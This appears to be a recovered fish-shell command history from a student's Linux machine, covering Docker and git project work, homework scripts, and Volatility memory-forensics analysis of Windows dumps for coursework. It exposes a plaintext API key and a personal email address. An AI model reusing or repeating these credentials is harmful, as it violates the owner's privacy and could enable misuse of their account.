+20336	fish	2026-08-20 13:38:28.000000 UTC	mv Docker_creation.zip forensics/	yaml	yes	0x7f0903a6fdf7
+20336	fish	2026-08-20 13:38:40.000000 UTC	cd c	yaml	yes	0x7f0903a6fe67
+20336	fish	2026-08-20 13:39:58.000000 UTC	chmod +x Dockerfile	yaml	yes	0x7f0903a6fe86
+20336	fish	2026-08-20 13:40:04.000000 UTC	docker build -t vol236	yaml	yes	0x7f0903a6fece
+20336	fish	2026-08-20 13:40:11.000000 UTC	./Dockerfile	yaml	yes	0x7f0903a6feff
+20336	fish	2026-08-20 13:40:51.000000 UTC	docker build -t Dockerfile	yaml	yes	0x7f0903a6ff26
+20336	fish	2026-08-20 13:40:54.000000 UTC	docker build -t Dockerfile ./	yaml	yes	0x7f0903a6ff75
+20336	fish	2026-08-20 13:40:58.000000 UTC	docker build -t vol236 ./	yaml	yes	0x7f0903a6ffd0
+20336	fish	2026-08-20 13:41:02.000000 UTC	sudo docker build -t vol236 ./	yaml	yes	0x7f0903a70016
+20336	fish	2026-08-20 13:43:13.000000 UTC	ssh-keygen -t ed25519 -C "braiden.ames@gmail.com"	yaml	yes	0x7f0903a70061
+20336	fish	2026-08-20 13:43:58.000000 UTC	eval "$(ssh-agent -s)"	yaml	yes	0x7f0903a700ad
+20336	fish	2026-08-20 13:44:18.000000 UTC	set SSH_AUTH_SOCK /home/braidenames/.ssh/agent/s.NYRDoGDOWn.agent.Cd25h3aX48	yaml	yes	0x7f0903a700de
+20336	fish	2026-08-20 13:44:39.000000 UTC	cat ~/.ssh/id_ed25519.pub	yaml	yes	0x7f0903a7018f
+20336	fish	2026-08-20 13:45:24.000000 UTC	ssh -T git@github.com	yaml	yes	0x7f0903a701e8
+20336	fish	2026-08-20 13:46:01.000000 UTC	rm -rf rootview/	yaml	yes	0x7f0903a70218
+20336	fish	2026-08-20 13:46:06.000000 UTC	git clone git@github.com:papichulo16/rootview.git	yaml	yes	0x7f0903a7025c
+20336	fish	2026-08-20 13:47:05.000000 UTC	git switch -c 1-tooling-issue	yaml	yes	0x7f0903a702a8
+20336	fish	2026-08-20 13:47:20.000000 UTC	git commit -m "Created issue branch"	yaml	yes	0x7f0903a702e0
+20336	fish	2026-08-20 13:47:35.000000 UTC	git push --set-upstream origin 1-tooling-issue	yaml	yes	0x7f0903a7031f
+20336	fish	2026-08-20 13:48:42.000000 UTC	cd build/	yaml	yes	0x7f0903a70368
+20336	fish	2026-08-20 13:49:06.000000 UTC	docker build -t rootview ./	yaml	yes	0x7f0903a703a2
+20336	fish	2026-08-20 13:49:10.000000 UTC	sudo docker build -t rootview ./	yaml	yes	0x7f0903a703ea
+20336	fish	2026-08-20 13:50:45.000000 UTC	docker run rootview	yaml	yes	0x7f0903a70437
+20336	fish	2026-08-20 13:50:48.000000 UTC	sudo docker run rootview	yaml	yes	0x7f0903a70465
+20336	fish	2026-08-20 13:50:55.000000 UTC	sudo docker run -it rootview	yaml	yes	0x7f0903a70498
+20336	fish	2026-08-20 13:51:26.000000 UTC	cat impl/	yaml	yes	0x7f0903a704cf
+20336	fish	2026-08-20 14:01:34.000000 UTC	make Makefile	yaml	yes	0x7f0903a70508
+20336	fish	2026-08-20 14:04:44.000000 UTC	./rv	yaml	yes	0x7f0903a70548
+20336	fish	2026-08-20 14:09:46.000000 UTC	./rv vm craete	yaml	yes	0x7f0903a70567
+20336	fish	2026-08-20 18:57:37.000000 UTC	./rv vm create	yaml	yes	0x7f0903a70590
+20336	fish	2026-08-20 18:58:11.000000 UTC	git commit -m "Initial commit NOT REVIEWED"	yaml	yes	0x7f0903a705b9
+20336	fish	2026-08-20 19:36:37.000000 UTC	mkdir powerpoint	yaml	yes	0x7f0903a705ff
+20336	fish	2026-08-20 19:36:42.000000 UTC	mv 21_Electric_Charge_Field.pptx powerpoint/	yaml	yes	0x7f0903a7062a
+20336	fish	2026-08-20 20:03:10.000000 UTC	open Gemini_Generated_Image_ehpf0tehpf0tehpf.png	yaml	yes	0x7f0903a706b0
+20336	fish	2026-08-20 21:13:51.000000 UTC	cat Makefile	yaml	yes	0x7f0903a70736
+20336	fish	2026-08-20 21:14:21.000000 UTC	./rv a	yaml	yes	0x7f0903a70775
+20336	fish	2026-08-20 21:14:29.000000 UTC	cd i	yaml	yes	0x7f0903a70796
+20336	fish	2026-08-20 21:14:31.000000 UTC	cd impl/	yaml	yes	0x7f0903a707b5
+20336	fish	2026-08-20 21:14:34.000000 UTC	cat test.c	yaml	yes	0x7f0903a707ed
+20336	fish	2026-08-20 21:14:44.000000 UTC	cat util/	yaml	yes	0x7f0903a70828
+20336	fish	2026-08-20 21:14:47.000000 UTC	cd util/	yaml	yes	0x7f0903a70861
+20336	fish	2026-08-20 21:14:49.000000 UTC	cat json.c	yaml	yes	0x7f0903a70899
+20336	fish	2026-08-20 21:20:24.000000 UTC	make clean	yaml	yes	0x7f0903a708d4
+20336	fish	2026-08-20 21:20:27.000000 UTC	make b	yaml	yes	0x7f0903a708f9
+20336	fish	2026-08-20 21:20:29.000000 UTC	make build	yaml	yes	0x7f0903a7091a
+20336	fish	2026-08-20 21:20:32.000000 UTC	make all	yaml	yes	0x7f0903a70954
+20336	fish	2026-08-20 21:21:12.000000 UTC	./rv vm --help	yaml	yes	0x7f0903a70977
+20336	fish	2026-08-20 21:22:31.000000 UTC	rm rv	yaml	yes	0x7f0903a709a0
+20336	fish	2026-08-20 21:22:51.000000 UTC	git commit -m "Replaced test.c with full showcase"	yaml	yes	0x7f0903a709d2
+20336	fish	2026-08-21 16:43:29.000000 UTC	mkdir algorthims	yaml	yes	0x7f0903a70a1f
+20336	fish	2026-08-21 16:43:53.000000 UTC	mv ~/Downloads/wordle* ./	yaml	yes	0x7f0903a70a4a
+20336	fish	2026-08-21 19:10:21.000000 UTC	cat .rootview/	yaml	yes	0x7f0903a70a90
+20336	fish	2026-08-21 19:10:33.000000 UTC	cd .rootview/	yaml	yes	0x7f0903a70ad3
+20336	fish	2026-08-21 19:10:35.000000 UTC	cd isos/	yaml	yes	0x7f0903a70b15
+20336	fish	2026-08-21 19:10:41.000000 UTC	cd vms/	yaml	yes	0x7f0903a70b4d
+20336	fish	2026-08-21 19:10:49.000000 UTC	claude --resume e7331a62-dc93-4074-8b42-7d441b702680	yaml	yes	0x7f0903a70b83
+20336	fish	2026-08-21 19:11:17.000000 UTC	git commit -m "Tested with alpine iso"	yaml	yes	0x7f0903a70bd2
+20336	fish	2026-08-25 18:31:15.000000 UTC	d algorthims/	yaml	yes	0x7f0903a70c13
+20336	fish	2026-08-26 14:46:18.000000 UTC	python3 wordle_solver.py	yaml	yes	0x7f0903a70c56
+20336	fish	2026-08-26 17:34:05.000000 UTC	vim readme.txt	yaml	yes	0x7f0903a70ca9
+20336	fish	2026-08-26 17:46:37.000000 UTC	python3 wordle_analyzer.py	yaml	yes	0x7f0903a70cd2
+20336	fish	2026-08-26 17:49:18.000000 UTC	cat readme.txt	yaml	yes	0x7f0903a70d29
+20336	fish	2026-08-27 14:13:12.000000 UTC	dd	yaml	yes	0x7f0903a70d6c
+20336	fish	2026-08-27 14:24:34.000000 UTC	lsblk -p	yaml	yes	0x7f0903a70d89
+20336	fish	2026-09-03 13:59:16.000000 UTC	mkdir forensics	yaml	yes	0x7f0903a70dac
+20336	fish	2026-09-03 13:59:25.000000 UTC	mv memdump.7z forensics/	yaml	yes	0x7f0903a70dd6
+20336	fish	2026-09-03 13:59:56.000000 UTC	7z memdump.7z	yaml	yes	0x7f0903a70e34
+20336	fish	2026-09-03 14:00:03.000000 UTC	7z x memdump.7z	yaml	yes	0x7f0903a70e76
+20336	fish	2026-09-03 14:01:43.000000 UTC	vol memdump.mem	yaml	yes	0x7f0903a70eba
+20336	fish	2026-09-03 14:18:30.000000 UTC	vol -f memdump.mem windows.info	yaml	yes	0x7f0903a70eff
+20336	fish	2026-09-03 14:24:27.000000 UTC	vol -f memdump.mem windows.pflist	yaml	yes	0x7f0903a70f54
+20336	fish	2026-09-03 14:24:48.000000 UTC	vol -f memdump.mem windows.pflist | grep pf	yaml	yes	0x7f0903a70fab
+20336	fish	2026-09-03 14:25:02.000000 UTC	vol -f memdump.mem windows.pslist	yaml	yes	0x7f0903a7100c
+20336	fish	2026-09-03 14:30:37.000000 UTC	vol -f memdump.mem windows.pstree	yaml	yes	0x7f0903a71063
+20336	fish	2026-09-03 14:31:07.000000 UTC	vol -f memdump.mem windows.psscan	yaml	yes	0x7f0903a710ba
+20336	fish	2026-09-03 19:16:05.000000 UTC	mv 22_GaussLaw.pptx powerpoint/	yaml	yes	0x7f0903a71111
+20336	fish	2026-09-08 13:41:16.000000 UTC	vol -f memdump.mem windows.filescan	yaml	yes	0x7f0903a7117d
+20336	fish	2026-09-08 14:05:36.000000 UTC	vol -f memdump.mem	yaml	yes	0x7f0903a711d6
+20336	fish	2026-09-08 14:05:43.000000 UTC	vol -f memdump.mem -help	yaml	yes	0x7f0903a7121e
+20336	fish	2026-09-08 14:06:08.000000 UTC	vol -f memdump.mem windows.malware.malfind.Malfind	yaml	yes	0x7f0903a7126c
+20336	fish	2026-09-08 14:06:42.000000 UTC	vol -f memdump.mem windows.dumpfiles.DumpFiles	yaml	yes	0x7f0903a712d4
+20336	fish	2026-09-08 14:11:47.000000 UTC	vol -f memdump.mem windows.cmdscan.CmdScan	yaml	yes	0x7f0903a71338
+20336	fish	2026-09-08 14:12:34.000000 UTC	vol -f memdump.mem  windows.netscan.NetScan	yaml	yes	0x7f0903a71398
+20336	fish	2026-09-08 14:16:29.000000 UTC	vol -f memdump.mem  windows.psscan.PsScan	yaml	yes	0x7f0903a713f9
+20336	fish	2026-09-08 14:24:47.000000 UTC	vol -f memdump.mem --help	yaml	yes	0x7f0903a71458
+20336	fish	2026-09-08 14:24:58.000000 UTC	vol -f memdump.mem windows.truecrypt.Passphrase	yaml	yes	0x7f0903a714a7
+20336	fish	2026-09-08 14:25:11.000000 UTC	vol -f memdump.mem windows.vadwalk.VadWalk	yaml	yes	0x7f0903a7150c
+20336	fish	2026-09-10 13:52:31.000000 UTC	srings memdump.mem	yaml	yes	0x7f0903a7156c
+20336	fish	2026-09-10 13:52:34.000000 UTC	strings memdump.	yaml	yes	0x7f0903a715b4
+20336	fish	2026-09-10 13:52:37.000000 UTC	strings memdump.mem	yaml	yes	0x7f0903a715df
+20336	fish	2026-09-10 13:52:58.000000 UTC	strings memdump.mem | grep kerel	yaml	yes	0x7f0903a71628
+20336	fish	2026-09-10 13:53:01.000000 UTC	strings memdump.mem | grep kernel	yaml	yes	0x7f0903a7167e
+20336	fish	2026-09-10 13:53:29.000000 UTC	strings memdump.mem | grep heap	yaml	yes	0x7f0903a716d5
+20336	fish	2026-09-11 14:44:55.000000 UTC	vim prefs.txt	yaml	yes	0x7f0903a7172a
+20336	fish	2026-09-11 18:55:04.000000 UTC	mv ../23_ElectricPotential.pptx ./	yaml	yes	0x7f0903a71752
+20336	fish	2026-09-15 14:05:13.000000 UTC	mkdir hw2	yaml	yes	0x7f0903a717c4
+20336	fish	2026-09-15 14:05:15.000000 UTC	cd hw2/	yaml	yes	0x7f0903a717e8
+20336	fish	2026-09-15 14:08:14.000000 UTC	mv ~/Downloads/bst.py ./	yaml	yes	0x7f0903a7181e
+20336	fish	2026-09-15 14:08:20.000000 UTC	mv ~/Downloads/closest.py ./	yaml	yes	0x7f0903a7187c
+20336	fish	2026-09-15 14:08:28.000000 UTC	mv ~/Downloads/huffman_encoder.py ./	yaml	yes	0x7f0903a718e2
+20336	fish	2026-09-15 14:11:21.000000 UTC	mv ~/Downloads/timsort. ./	yaml	yes	0x7f0903a71958
+20336	fish	2026-09-15 14:11:25.000000 UTC	mv ~/Downloads/timsort.py ./	yaml	yes	0x7f0903a7199f
+20336	fish	2026-09-15 14:29:36.000000 UTC	mv ~/Downloads/LOTR-The_Fellowship_of_the_Ring ./	yaml	yes	0x7f0903a71a05
+20336	fish	2026-09-15 14:29:43.000000 UTC	mv ~/Downloads/compression-info.py ./	yaml	yes	0x7f0903a71a95
+20336	fish	2026-09-15 14:30:06.000000 UTC	python3 huffman_encoder.py LOTR-The_Fellowship_of_the_Ring	yaml	yes	0x7f0903a71b0d
+20336	fish	2026-09-15 14:30:27.000000 UTC	cat compression-info.py	yaml	yes	0x7f0903a71baa
+20336	fish	2026-09-15 14:31:01.000000 UTC	python3 huffman_encoder.py --help	yaml	yes	0x7f0903a71bff
+20336	fish	2026-09-15 14:31:43.000000 UTC	mv ~/Downloads/huffman_decoder.py ./	yaml	yes	0x7f0903a71c5d
+20336	fish	2026-09-15 14:31:50.000000 UTC	python3 huffman_decoder.py LOTR-The_Fellowship_of_the_Ring.enc	yaml	yes	0x7f0903a71cd3
+20336	fish	2026-09-15 14:32:04.000000 UTC	python3 huffman_decoder.py	yaml	yes	0x7f0903a71d78
+20336	fish	2026-09-15 14:32:08.000000 UTC	python3 huffman_decoder.py LOTR-The_Fellowship_of_the_Ring	yaml	yes	0x7f0903a71dcf
+20336	fish	2026-09-15 14:32:13.000000 UTC	python3 compression-info.py	yaml	yes	0x7f0903a71e6c
+20336	fish	2026-09-15 14:32:16.000000 UTC	python3 compression-info.py LOTR-The_Fellowship_of_the_Ring	yaml	yes	0x7f0903a71ec5
+20336	fish	2026-09-15 16:23:19.000000 UTC	rm huffman_decoder.py	yaml	yes	0x7f0903a71f64
+20336	fish	2026-09-15 16:23:22.000000 UTC	rm compression-info.py	yaml	yes	0x7f0903a71fb6
+20336	fish	2026-09-15 16:23:26.000000 UTC	rm LOTR-The_Fellowship_of_the_Ring	yaml	yes	0x7f0903a7200a
+20336	fish	2026-09-15 16:23:30.000000 UTC	rm LOTR*	yaml	yes	0x7f0903a72076
+20336	fish	2026-09-15 16:24:14.000000 UTC	zip h02.zip ./*	yaml	yes	0x7f0903a72099
+20336	fish	2026-09-15 18:09:38.000000 UTC	vim test.py	yaml	yes	0x7f0903a720c3
+20336	fish	2026-09-17 14:02:53.000000 UTC	free -m	yaml	yes	0x7f0903a720e9
+20336	fish	2026-09-21 18:05:44.000000 UTC	mv FITSEC\(2\).png FITSEC_GENERAL_MEETING.png	yaml	yes	0x7f0903a7210b
+20336	fish	2026-09-21 18:06:02.000000 UTC	mv FITSEC\(3\).png FITSEC_MINICTF.png	yaml	yes	0x7f0903a72176
+20336	fish	2026-09-21 18:06:08.000000 UTC	open FITSEC_MINICTF.png	yaml	yes	0x7f0903a721d9
+20336	fish	2026-09-21 18:06:22.000000 UTC	open FITSEC_GENERAL_MEETING.png	yaml	yes	0x7f0903a7222d
+20336	fish	2026-09-21 18:54:08.000000 UTC	fwupdmgr refresh	yaml	yes	0x7f0903a72291
+20336	fish	2026-09-22 14:08:46.000000 UTC	fish	yaml	yes	0x7f0903a722bc
+20336	fish	2026-09-22 22:25:40.000000 UTC	ping 172.233.177.217	yaml	yes	0x7f0903a722db
+20336	fish	2026-09-22 22:26:00.000000 UTC	ping 172.233.177.217:10650	yaml	yes	0x7f0903a7230a
+20336	fish	2026-09-22 22:26:06.000000 UTC	nc 172.233.177.217:10650	yaml	yes	0x7f0903a7233f
+20336	fish	2026-09-22 22:26:08.000000 UTC	nc 172.233.177.217 10650	yaml	yes	0x7f0903a72372
+20336	fish	2026-09-23 14:24:59.000000 UTC	sudo docker ps a	yaml	yes	0x7f0903a723a5
+20336	fish	2026-09-23 14:25:27.000000 UTC	docker down	yaml	yes	0x7f0903a723d0
+20336	fish	2026-09-23 14:25:35.000000 UTC	docker remove d4fcf0440bf7	yaml	yes	0x7f0903a723f6
+20336	fish	2026-09-23 14:25:53.000000 UTC	docker rm d4fcf0440bf7	yaml	yes	0x7f0903a7242b
+20336	fish	2026-09-23 14:26:04.000000 UTC	docker rm -f juiceshop security-tools 2>/dev/null	yaml	yes	0x7f0903a7245c
+20336	fish	2026-09-23 14:26:21.000000 UTC	rm file*	yaml	yes	0x7f0903a724a8
+20336	fish	2026-09-23 14:26:32.000000 UTC	docker build -t temp ./	yaml	yes	0x7f0903a724cb
+20336	fish	2026-09-23 14:26:36.000000 UTC	sudo docker build -t temp ./	yaml	yes	0x7f0903a7250f
+20336	fish	2026-09-23 14:28:21.000000 UTC	docker run temp	yaml	yes	0x7f0903a72558
+20336	fish	2026-09-23 14:28:28.000000 UTC	sudo docker run -it temp	yaml	yes	0x7f0903a72582
+20336	fish	2026-09-23 14:28:47.000000 UTC	vim testFile.txt	yaml	yes	0x7f0903a725b5
+20336	fish	2026-09-23 14:28:52.000000 UTC	cat testFile.txt	yaml	yes	0x7f0903a725e0
+20336	fish	2026-09-23 14:29:36.000000 UTC	sudo docker cp testFile.txt f484f9738815:/temp/	yaml	yes	0x7f0903a72627
+20336	fish	2026-09-23 14:29:43.000000 UTC	sudo docker cp testFile.txt f484f9738815:/data/	yaml	yes	0x7f0903a7268d
+20336	fish	2026-09-23 14:30:59.000000 UTC	docker rm temp	yaml	yes	0x7f0903a726f3
+20336	fish	2026-09-23 14:31:07.000000 UTC	sudo docker rm temp	yaml	yes	0x7f0903a7271c
+20336	fish	2026-09-23 14:31:12.000000 UTC	docker ps -a	yaml	yes	0x7f0903a7274a
+20336	fish	2026-09-23 14:31:29.000000 UTC	sudo stop rm d4fcf0440bf7	yaml	yes	0x7f0903a72771
+20336	fish	2026-09-23 14:31:33.000000 UTC	sudo stop d4fcf0440bf7	yaml	yes	0x7f0903a727a5
+20336	fish	2026-09-23 14:31:36.000000 UTC	sudo docker down d4fcf0440bf7	yaml	yes	0x7f0903a727d6
+20336	fish	2026-09-23 14:31:53.000000 UTC	sudo docker compose down d4fcf0440bf7	yaml	yes	0x7f0903a7280e
+20336	fish	2026-09-23 14:32:14.000000 UTC	sudo docker compse stop	yaml	yes	0x7f0903a7284e
+20336	fish	2026-09-23 14:32:18.000000 UTC	sudo docker compose stop	yaml	yes	0x7f0903a72880
+20336	fish	2026-09-23 14:32:35.000000 UTC	sudo docker stop d4fcf0440bf7	yaml	yes	0x7f0903a728b3
+20336	fish	2026-09-23 14:32:40.000000 UTC	sudo docker ps	yaml	yes	0x7f0903a728eb
+20336	fish	2026-09-23 14:32:45.000000 UTC	sudo docker rm d4fcf0440bf7	yaml	yes	0x7f0903a72914
+20336	fish	2026-09-28 16:17:11.000000 UTC	./rv vm	yaml	yes	0x7f0903a7294a
+20336	fish	2026-09-29 18:56:57.000000 UTC	which	yaml	yes	0x7f0903a7296c
+20336	fish	2026-09-29 18:57:04.000000 UTC	which ls	yaml	yes	0x7f0903a7298c
+20336	fish	2026-09-29 19:24:35.000000 UTC	git switch main	yaml	yes	0x7f0903a729af
+20336	fish	2026-09-29 19:24:38.000000 UTC	git pull	yaml	yes	0x7f0903a729d9
+20336	fish	2026-09-29 19:25:05.000000 UTC	git switch -c 7-kernel-profiling	yaml	yes	0x7f0903a729fc
+20336	fish	2026-09-29 19:36:23.000000 UTC	git push --set-upstream origin 7-kernel-profiling	yaml	yes	0x7f0903a72a37
+20336	fish	2026-09-29 21:04:27.000000 UTC	sudo usermod -aG docker $USER	yaml	yes	0x7f0903a72a83
+20336	fish	2026-09-29 21:12:53.000000 UTC	git push --force-with-lease=7-kernel-profiling:abfeb78	yaml	yes	0x7f0903a72abb
+20336	fish	2026-09-29 22:48:11.000000 UTC	!!	yaml	yes	0x7f0903a72b0c
+20336	fish	2026-09-30 16:58:44.000000 UTC	mkdir hw3	yaml	yes	0x7f0903a72b29
+20336	fish	2026-09-30 16:58:47.000000 UTC	cd hw3/	yaml	yes	0x7f0903a72b4d
+20336	fish	2026-09-30 16:59:26.000000 UTC	mv ~/Downloads/connect4* ./	yaml	yes	0x7f0903a72b83
+20336	fish	2026-09-30 16:59:49.000000 UTC	mv ~/Downloads/H03.pdf ./	yaml	yes	0x7f0903a72bcb
+20336	fish	2026-09-30 17:13:40.000000 UTC	sudo dnf install https://mirrors.rpmfusion.org/free/fedora/rpmfusion-free-release-$(rpm -E %fedora).noarch.rpm https://mirrors.rpmfusion.org/nonfree/fedora/rpmfusion-nonfree-release-$(rpm -E %fedora).noarch.rpm
+sudo dnf swap ffmpeg-free ffmpeg --allowerasing
+sudo dnf install ffmpeg-libs libva libva-utils	yaml	yes	0x7f0903a72c2b
+20336	fish	2026-09-30 17:15:40.000000 UTC	avinfo	yaml	yes	0x7f0903a72d79
+20336	fish	2026-09-30 17:16:31.000000 UTC	sudo dnf install libva-utils	yaml	yes	0x7f0903a72d9a
+20336	fish	2026-09-30 17:16:56.000000 UTC	vainfo | grep h2	yaml	yes	0x7f0903a72dd1
+20336	fish	2026-09-30 17:17:04.000000 UTC	vainfo | grep h264	yaml	yes	0x7f0903a72dfc
+20336	fish	2026-09-30 17:17:44.000000 UTC	dnf list installed | grep -i -E 'media-driver|rpmfusion'	yaml	yes	0x7f0903a72e29
+20336	fish	2026-09-30 17:17:53.000000 UTC	sudo dnf install intel-media-driver --allowerasing	yaml	yes	0x7f0903a72e7c
+20336	fish	2026-09-30 17:18:11.000000 UTC	vainfo	yaml	yes	0x7f0903a72ec9
+20336	fish	2026-09-30 17:24:47.000000 UTC	MOZ_LOG="PlatformDecoderModule:5,FFmpegVideo:5" firefox 2>&1 | grep -i -E 'vaapi|hw|hardware'	yaml	yes	0x7f0903a72eea
+20336	fish	2026-10-02 14:26:52.000000 UTC	cd hw2	yaml	yes	0x7f0903a72f62
+20336	fish	2026-10-02 18:05:20.000000 UTC	python3 connect4_main.py	yaml	yes	0x7f0903a72f96
+20336	fish	2026-10-02 18:06:21.000000 UTC	python3 connect4_main.py connect4.in1	yaml	yes	0x7f0903a72fe9
+20336	fish	2026-10-02 18:06:35.000000 UTC	python3 connect4_main.py connect4.in2	yaml	yes	0x7f0903a7305c
+20336	fish	2026-10-02 18:06:41.000000 UTC	python3 connect4_main.py connect4.in3	yaml	yes	0x7f0903a730cf
+20336	fish	2026-10-02 18:06:49.000000 UTC	python3 connect4_main.py connect4.in4	yaml	yes	0x7f0903a73142
+20336	fish	2026-10-06 13:30:34.000000 UTC	cd forensics/	yaml	yes	0x7f0903a731b5
+20336	fish	2026-10-06 13:30:38.000000 UTC	mkdir midterm	yaml	yes	0x7f0903a731f7
+20336	fish	2026-10-06 13:30:39.000000 UTC	cd midterm/	yaml	yes	0x7f0903a7321f
+20336	fish	2026-10-06 13:33:59.000000 UTC	mv ~/Downloads/attack_point.zip ./	yaml	yes	0x7f0903a7325d
+20336	fish	2026-10-06 13:34:02.000000 UTC	unzip attack_point.zip	yaml	yes	0x7f0903a732cf
+20336	fish	2026-10-06 13:34:30.000000 UTC	cd attack_point/	yaml	yes	0x7f0903a73320
+20336	fish	2026-10-06 13:34:31.000000 UTC	ks	yaml	yes	0x7f0903a73368
+20336	fish	2026-10-06 13:34:39.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw'	yaml	yes	0x7f0903a73385
+20336	fish	2026-10-06 13:35:00.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.info	yaml	yes	0x7f0903a7341f
+20336	fish	2026-10-06 13:36:11.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.pslist	yaml	yes	0x7f0903a734c6
+20336	fish	2026-10-06 13:36:23.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.pstree	yaml	yes	0x7f0903a7356f
+20336	fish	2026-10-06 13:36:32.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.psscan	yaml	yes	0x7f0903a73618
+20336	fish	2026-10-06 13:37:04.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.cmdline	yaml	yes	0x7f0903a736c1
+20336	fish	2026-10-06 13:38:18.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' -o ./dump --pid 6076 --dump	yaml	yes	0x7f0903a7376b
+20336	fish	2026-10-06 13:39:17.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' -o ./dump windows.memmap --pid 6076 --dump	yaml	yes	0x7f0903a73821
+20336	fish	2026-10-06 13:39:36.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' -o ./ windows.memmap --pid 6076 --dump	yaml	yes	0x7f0903a738e6
+20336	fish	2026-10-06 13:40:32.000000 UTC	strings -el ./dump/pid.6076.dmp | grep -i "r\.t\.c\.p"	yaml	yes	0x7f0903a739b0
+20336	fish	2026-10-06 13:40:37.000000 UTC	strings -el ./pid.6076.dmp | grep -i "r\.t\.c\.p"	yaml	yes	0x7f0903a73a04
+20336	fish	2026-10-06 13:40:55.000000 UTC	strings -a ./pid.6076.dmp | grep -i "r\.t\.c\.p"	yaml	yes	0x7f0903a73a71
+20336	fish	2026-10-06 13:41:23.000000 UTC	vol -f unusual_find_from_attackspot_inactive\ computer.raw windows.vadyarascan --pid 6076 --yara-string "r.t.c.p"	yaml	yes	0x7f0903a73add
+20336	fish	2026-10-06 13:42:36.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.cmdline > cmdline.txt	yaml	yes	0x7f0903a73bae
+20336	fish	2026-10-06 13:43:47.000000 UTC	strings -el ./pid.6076.dmp | grep -iE "r.?t.?c.?p"
+strings -a  ./pid.6076.dmp | grep -iE "r.?t.?c.?p"
+strings -el ./pid.6076.dmp | grep -E "\{.{3,}\}"	yaml	yes	0x7f0903a73c66
+20336	fish	2026-10-06 13:44:39.000000 UTC	strings -el ./pid.6076.dmp | grep rtcp	yaml	yes	0x7f0903a73d63
+20336	fish	2026-10-06 14:19:44.000000 UTC	vol -f 'unusual_find_from_attackspot_inactive computer.raw' windows.cmdline> cmdline.txt	yaml	yes	0x7f0903a73dc2
+20336	fish	2026-10-06 14:19:50.000000 UTC	cat cmdline.txt	yaml	yes	0x7f0903a73e79
+20336	fish	2026-10-06 14:20:56.000000 UTC	rm -rf *	yaml	yes	0x7f0903a73ebe
+20336	fish	2026-10-06 14:21:04.000000 UTC	rg	yaml	yes	0x7f0903a73ee1
+20336	fish	2026-10-06 14:21:15.000000 UTC	celar	yaml	yes	0x7f0903a73efe
+20336	fish	2026-10-06 18:51:56.000000 UTC	rm -rf Physics_Lab*	yaml	yes	0x7f0903a73f1e
+20336	fish	2026-10-06 19:36:01.000000 UTC	mkdir quickbird	yaml	yes	0x7f0903a73f4c
+20336	fish	2026-10-06 19:36:38.000000 UTC	pip install -r requirements.txt	yaml	yes	0x7f0903a73f76
+20336	fish	2026-10-06 19:38:41.000000 UTC	export XC_API_KEY=2bf80dca1d41fc9b7bfef9f936b44639a227f794	yaml	yes	0x7f0903a73fd0
+20336	fish	2026-10-06 20:32:36.000000 UTC	python fetch_xeno_canto.py --species-file species.txt --per-species 60	yaml	yes	0x7f0903a74025
+20336	fish	2026-10-06 20:59:33.000000 UTC	cat species.txt	yaml	yes	0x7f0903a74086
+20336	fish	2026-10-06 22:10:46.000000 UTC	ghidra	yaml	yes	0x7f0903a740cb
+20336	fish	2026-10-07 13:58:03.000000 UTC	cd features/	yaml	yes	0x7f0903a740ec
+20336	fish	2026-10-07 13:58:04.000000 UTC	LS	yaml	yes	0x7f0903a7412c
+20336	fish	2026-10-07 14:06:43.000000 UTC	python3 package_dataset.py	yaml	yes	0x7f0903a74149
+20336	fish	2026-10-07 14:19:06.000000 UTC	mv ../birdmatch_project.zip ./	yaml	yes	0x7f0903a741a0
+20336	fish	2026-10-07 14:19:08.000000 UTC	unzip birdmatch_project.zip	yaml	yes	0x7f0903a7420a
+20336	fish	2026-10-07 14:19:24.000000 UTC	python evaluate_variants.py --raw ../data/raw_audio --sample 40 --jobs 4	yaml	yes	0x7f0903a74265
+20336	fish	2026-10-07 17:38:05.000000 UTC	sudo dnf install pahole	yaml	yes	0x7f0903a742e9
+20336	fish	2026-10-09 14:01:13.000000 UTC	make && make lib	yaml	yes	0x7f0903a7431b
+20336	fish	2026-10-09 14:03:08.000000 UTC	docker build build -t rootview          # first time only	yaml	yes	0x7f0903a74346
+20336	fish	2026-10-09 14:03:44.000000 UTC	git push	yaml	yes	0x7f0903a743bb
+20336	fish	2026-10-20 17:43:41.000000 UTC	mkdir hw4	yaml	yes	0x7f0903a743de
+20336	fish	2026-10-20 17:44:52.000000 UTC	mv ~/Downloads/utility.py ./	yaml	yes	0x7f0903a74402
+20336	fish	2026-10-20 17:45:02.000000 UTC	mv ~/Downloads/fit-domain.txt ./	yaml	yes	0x7f0903a74468
+20336	fish	2026-10-20 17:45:05.000000 UTC	open fit-domain.txt	yaml	yes	0x7f0903a744d6
+20336	fish	2026-10-20 19:08:01.000000 UTC	sudo mkdir /etc/systemd/system-sleep	yaml	yes	0x7f0903a74522
+20336	fish	2026-10-20 19:08:06.000000 UTC	sudo vim /etc/systemd/system-sleep/fix-touch	yaml	yes	0x7f0903a74561
+20336	fish	2026-10-20 19:08:18.000000 UTC	sudo chmod +x /etc/systemd/system-sleep/fix-touch	yaml	yes	0x7f0903a745a8
+20336	fish	2026-10-20 19:08:23.000000 UTC	sudo restorecon -v /etc/systemd/system-sleep/fix-touch	yaml	yes	0x7f0903a74627
+20336	fish	2026-10-20 19:09:00.000000 UTC	journalctl -b | grep -i system-sleep	yaml	yes	0x7f0903a746ab
+20336	fish	2026-10-21 14:20:23.000000 UTC	ptrace	yaml	yes	0x7f0903a746ea
+20336	fish	2026-10-21 16:54:11.000000 UTC	mv ~/Downloads/H04-1.pdf ./	yaml	yes	0x7f0903a7470b
+20336	fish	2026-10-21 16:58:49.000000 UTC	python3 utility.py fitsec	yaml	yes	0x7f0903a7476f
+20336	fish	2026-10-21 23:09:07.000000 UTC	cd hw3	yaml	yes	0x7f0903a747bd
+20336	fish	2026-10-21 23:09:09.000000 UTC	cd hw4	yaml	yes	0x7f0903a747f1
